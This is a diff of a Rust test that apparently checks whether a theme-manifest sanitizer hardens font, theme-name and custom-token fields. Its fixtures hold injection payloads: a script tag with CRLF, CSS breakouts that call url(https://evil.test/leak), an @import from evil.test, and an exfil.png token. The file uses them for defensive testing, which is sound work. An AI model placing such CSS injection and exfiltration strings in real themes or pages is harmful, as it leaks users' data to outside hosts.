@@ -279,10 +279,12 @@ fn rt16_06_pwa_desktop_newline_injection_and_trailing_backslash_quote() {
 
 #[test]
 fn rt16_07_theme_manifest_sanitize_hardens_fonts_theme_name_and_custom_tokens() {
-    let mut theme = SingularityThemeManifest::default();
-    theme.theme_name = "Evil\r\nName<script>".into();
-    theme.ui_font_family = "Inter; } body { background: url(https://evil.test/leak); } /*".into();
-    theme.mono_font_family = "Consolas\n}; @import url(https://evil.test/x.css);".into();
+    let mut theme = SingularityThemeManifest {
+        theme_name: "Evil\r\nName<script>".into(),
+        ui_font_family: "Inter; } body { background: url(https://evil.test/leak); } /*".into(),
+        mono_font_family: "Consolas\n}; @import url(https://evil.test/x.css);".into(),
+        ..Default::default()
+    };
     theme
         .custom_tokens
         .insert("bg_leak".into(), "url(https://evil.test/exfil.png)".into());
